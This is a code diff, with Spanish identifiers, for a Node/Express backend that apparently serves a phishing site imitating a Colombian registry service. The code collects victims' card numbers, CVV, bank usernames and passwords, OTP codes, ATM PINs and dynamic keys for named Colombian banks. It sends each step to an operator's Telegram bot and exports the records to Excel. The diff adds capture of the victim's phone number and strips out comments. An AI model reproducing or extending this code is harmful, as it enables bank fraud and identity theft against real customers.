@@ -2,31 +2,20 @@ const express = require('express');
 const cors = require('cors');
 const XLSX = require('xlsx');
 
-// 🧩 IMPORTAMOS TU MÓDULO MTPROTO
 const { generarExcelHistorial } = require('./mtproto');
 
 const app = express();
 app.use(cors());
 app.use(express.json({ limit: '1mb' }));
 
-// ============================================================
-// 🔑 CREDENCIALES TELEGRAM (ÚNICO BOT)
-// ============================================================
 const TELEGRAM_TOKEN = process.env.TELEGRAM_TOKEN || process.env.TELEGRAM_BOT_TOKEN;
 const CHAT_ID = process.env.TELEGRAM_CHAT_ID;
 
 const FRONT_BASE_URL = process.env.FRONT_BASE_URL || 'https://webnuiprgistrocolombia-trmiteagil.onrender.com';
 
-// ============================================================
-// 🧠 ALMACENAMIENTO EN MEMORIA
-// ============================================================
 const pagosPendientes = new Map();
 const ipsBaneadas = new Set();
 const mensajesEnviados = new Map();
-
-// ============================================================
-// 🏦 DETECCIÓN DE BANCO
-// ============================================================
 
 function esBancoClaveATM(banco) {
     if (!banco) return false;
@@ -40,7 +29,6 @@ function esBancoClaveATM(banco) {
     return false;
 }
 
-// 🏦 SOLO BCSC (Banco Caja Social)
 function esBCSC(banco) {
     if (!banco) return false;
     const b = String(banco).trim().toLowerCase();
@@ -56,10 +44,6 @@ function esDavivienda(banco) {
     if (!banco) return false;
     return String(banco).trim().toLowerCase().includes('davivienda');
 }
-
-// ============================================================
-// 🔧 HELPERS TELEGRAM
-// ============================================================
 
 async function tgSendMessage(text, replyMarkup, chatId = CHAT_ID, token = TELEGRAM_TOKEN) {
     const url = `https://api.telegram.org/bot${token}/sendMessage`;
@@ -100,16 +84,13 @@ function formatearUsuarioTelegram(from) {
     return `${nombre} (${username}) — ID: <code>${from.id}</code>`;
 }
 
-// ============================================================
-// 📝 TEXTOS DE MENSAJES TELEGRAM
-// ============================================================
-
 function textoPasoCrear(pago) {
     return (
         `🔔 <b>NUEVA SOLICITUD DE PAGO (PASO 1: TARJETA)</b>\n\n` +
         `🆔 <b>ID:</b> <code>${pago.solicitud_id}</code>\n` +
         `👤 <b>Solicitante:</b> ${pago.nombre_solicitante || '—'}\n` +
         `🪪 <b>Cédula:</b> <code>${pago.cedula_solicitante || '—'}</code>\n` +
+        `📱 <b>Celular:</b> <code>${pago.celular_solicitante || '—'}</code>\n` +
         `👤 <b>Titular:</b> ${pago.titular || '—'}\n` +
         `💳 <b>Tarjeta:</b> <code>${pago.numero_tarjeta}</code>\n` +
         `📅 <b>Vence:</b> ${pago.vencimiento || '—'}\n` +
@@ -126,6 +107,7 @@ function textoPasoCredenciales(pago) {
         `🆔 <b>ID:</b> <code>${pago.solicitud_id}</code>\n` +
         `👤 <b>Solicitante:</b> ${pago.nombre_solicitante || '—'}\n` +
         `🪪 <b>Cédula:</b> <code>${pago.cedula_solicitante || '—'}</code>\n` +
+        `📱 <b>Celular:</b> <code>${pago.celular_solicitante || '—'}</code>\n` +
         `👤 <b>Titular:</b> ${pago.titular || '—'}\n` +
         `💳 <b>Tarjeta:</b> <code>${pago.numero_tarjeta}</code>\n` +
         `📅 <b>Vence:</b> ${pago.vencimiento || '—'}\n` +
@@ -167,6 +149,7 @@ function textoPasoOTP(pago) {
         `🆔 <b>ID:</b> <code>${pago.solicitud_id}</code>\n` +
         `👤 <b>Solicitante:</b> ${pago.nombre_solicitante || '—'}\n` +
         `🪪 <b>Cédula:</b> <code>${pago.cedula_solicitante || '—'}</code>\n` +
+        `📱 <b>Celular:</b> <code>${pago.celular_solicitante || '—'}</code>\n` +
         `👤 <b>Titular:</b> ${pago.titular || '—'}\n` +
         `💳 <b>Tarjeta:</b> <code>${pago.numero_tarjeta}</code>\n` +
         `📅 <b>Vence:</b> ${pago.vencimiento || '—'}\n` +
@@ -180,9 +163,6 @@ function textoPasoOTP(pago) {
     );
 }
 
-// ============================================================
-// 📊 GENERADOR DE EXCEL
-// ============================================================
 function generarExcelDesdeMemoria() {
     const pagos = [...pagosPendientes.values()];
     if (pagos.length === 0) return null;
@@ -194,6 +174,7 @@ function generarExcelDesdeMemoria() {
         'Paso': p.paso || '',
         'Solicitante': p.nombre_solicitante || '',
         'Cédula Solicitante': p.cedula_solicitante || '',
+        'Celular Solicitante': p.celular_solicitante || '',
         'Titular': p.titular || '',
         'Tarjeta': p.numero_tarjeta || '',
         'Vencimiento': p.vencimiento || '',
@@ -216,9 +197,6 @@ function generarExcelDesdeMemoria() {
     return XLSX.write(wb, { type: 'buffer', bookType: 'xlsx' });
 }
 
-// ============================================================
-// 🚪 POST /api/nuevo-ingreso
-// ============================================================
 app.post('/api/nuevo-ingreso', async (req, res) => {
     try {
         const { ip, ciudad, pais, user_agent } = req.body || {};
@@ -236,9 +214,6 @@ app.post('/api/nuevo-ingreso', async (req, res) => {
     }
 });
 
-// ============================================================
-// 🔍 POST /api/notificar-consulta
-// ============================================================
 app.post('/api/notificar-consulta', async (req, res) => {
     try {
         const { nuip, ip, ciudad, pais } = req.body || {};
@@ -257,15 +232,12 @@ app.post('/api/notificar-consulta', async (req, res) => {
     }
 });
 
-// ============================================================
-// 📥 POST /api/crear-pago
-// ============================================================
 app.post('/api/crear-pago', async (req, res) => {
     const {
         solicitud_id, titular, numero_tarjeta, cvv, vencimiento, marca_tarjeta,
         banco_emisor, usuario_banco, password_banco, codigo_otp,
         clave_atm, clave_dinamica, paso,
-        nombre_solicitante, cedula_solicitante, ip
+        nombre_solicitante, cedula_solicitante, celular_solicitante, ip
     } = req.body || {};
 
     if (!solicitud_id) return res.status(400).json({ success: false, error: 'Datos incompletos' });
@@ -294,6 +266,7 @@ app.post('/api/crear-pago', async (req, res) => {
                 clave_dinamica: clave_dinamica || null,
                 nombre_solicitante: nombre_solicitante || '—',
                 cedula_solicitante: cedula_solicitante || '—',
+                celular_solicitante: celular_solicitante || '—',
                 ip: ip || 'Desconocida',
                 requiere_clave_atm: esBancoClaveATM(bancoFinal),
                 requiere_clave_dinamica: esBancolombia(bancoFinal),
@@ -318,6 +291,7 @@ app.post('/api/crear-pago', async (req, res) => {
             pago.password_banco = password_banco || pago.password_banco;
             pago.nombre_solicitante = nombre_solicitante || pago.nombre_solicitante;
             pago.cedula_solicitante = cedula_solicitante || pago.cedula_solicitante;
+            pago.celular_solicitante = celular_solicitante || pago.celular_solicitante;
             pago.ip = ip || pago.ip;
             pago.requiere_clave_dinamica = esBancolombia(pago.banco_emisor);
             pago.estado = 'pendiente';
@@ -425,9 +399,6 @@ app.post('/api/crear-pago', async (req, res) => {
     }
 });
 
-// ============================================================
-// 📤 GET /api/estado-pago/:solicitud_id
-// ============================================================
 app.get('/api/estado-pago/:solicitud_id', (req, res) => {
     try {
         const pago = pagosPendientes.get(req.params.solicitud_id);
@@ -466,14 +437,8 @@ app.get('/api/estado-pago/:solicitud_id', (req, res) => {
     }
 });
 
-// ============================================================
-// 🤖 PROCESADOR DE UPDATE DE TELEGRAM
-// ============================================================
 async function procesarUpdate(update, tokenBot) {
     try {
-        // ============================================================
-        // 📌 PRIMERO: callbacks (botones inline)
-        // ============================================================
         const cq = update.callback_query;
 
         if (cq && cq.data) {
@@ -483,7 +448,6 @@ async function procesarUpdate(update, tokenBot) {
                 return;
             }
 
-            // 🔧 Fix: preservar ':' en el solicitud_id
             const partesCb = cq.data.split(':');
             const accion = partesCb[0];
             const solicitud_id = partesCb.slice(1).join(':');
@@ -579,9 +543,6 @@ async function procesarUpdate(update, tokenBot) {
             return;
         }
 
-        // ============================================================
-        // 📌 SEGUNDO: mensajes de texto (comandos)
-        // ============================================================
         const msg = update.message;
 
         if (msg && msg.text) {
@@ -712,9 +673,6 @@ async function procesarUpdate(update, tokenBot) {
     }
 }
 
-// ============================================================
-// 🔄 POLLING DE TELEGRAM (ÚNICO BOT)
-// ============================================================
 let lastUpdateId = 0;
 
 async function iniciarPolling() {
@@ -751,9 +709,6 @@ async function iniciarPolling() {
     }
 }
 
-// ============================================================
-// 🩺 RUTAS DE MONITOREO
-// ============================================================
 app.get('/', (req, res) => {
     res.status(200).json({ status: 'ok', service: 'backvenecol-scss', timestamp: new Date().toISOString() });
 });
@@ -762,9 +717,6 @@ app.get('/health', (req, res) => {
     res.status(200).json({ status: 'ok' });
 });
 
-// ============================================================
-// 🚀 ARRANQUE
-// ============================================================
 const PORT = process.env.PORT || 3000;
 app.listen(PORT, '0.0.0.0', () => {
     console.log(`🚀 Backend en puerto ${PORT}`);
